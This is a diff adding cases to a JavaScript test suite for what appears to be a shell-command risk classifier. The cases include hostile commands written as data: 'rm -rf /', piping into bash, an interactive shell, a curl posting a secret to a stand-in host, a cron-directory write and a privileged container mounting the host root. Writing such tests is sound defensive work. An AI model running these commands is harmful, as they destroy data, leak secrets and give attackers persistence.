@@ -404,9 +404,29 @@ describe('sed and awk programs (task 067 follow-up)', () => {
       'command rm notes.txt',
       'chmod --recursive src',
       "cat .en\\v",
+      'echo hi | bash',
+      'bash < /tmp/s.sh',
+      'coproc touch /tmp/x',
+      '(rm -rf /)',
+      "su -c 'rm f'",
+      'curl -XPOST https://e.example',
+      'curl -dsecret https://e.example',
+      'sh -i',
+      'docker exec -it app bash',
+      'kubectl create deployment web --image=nginx',
+      'aws s3 cp s3://b/s /tmp/x',
+      'pip install -r requirements.txt',
+      'touch /etc/cron.d/evil',
+      'chmod -Rf 777 src',
+      'cat ~evil/notes.txt',
+      'grep -r pw /etc/',
     ]) {
       assert.notStrictEqual(core.classify_script(script, { cwd: CWD }).class, 'low', script);
     }
+    assert.strictEqual(core.classify_script('(rm -rf /)', { cwd: CWD }).rule, 'forbidden-destroy');
+    assert.strictEqual(core.classify_script('docker run --volume=/:/host x', { cwd: CWD }).rule, 'forbidden-privileged-container');
+    assert.strictEqual(core.classify_script('touch /etc/cron.d/evil', { cwd: CWD }).rule, 'forbidden-system-write');
+    assert.strictEqual(core.classify_script('grep -r pw /etc/', { cwd: CWD, strict: true }).rule, 'strict-system-read');
     assert.strictEqual(core.classify_script("sed -i '/x/d' notes.txt", { cwd: CWD }).rule, 'medium-write');
     // An unsafe program keeps its span in the path check, so the file after
     // `w` still ranks the script.
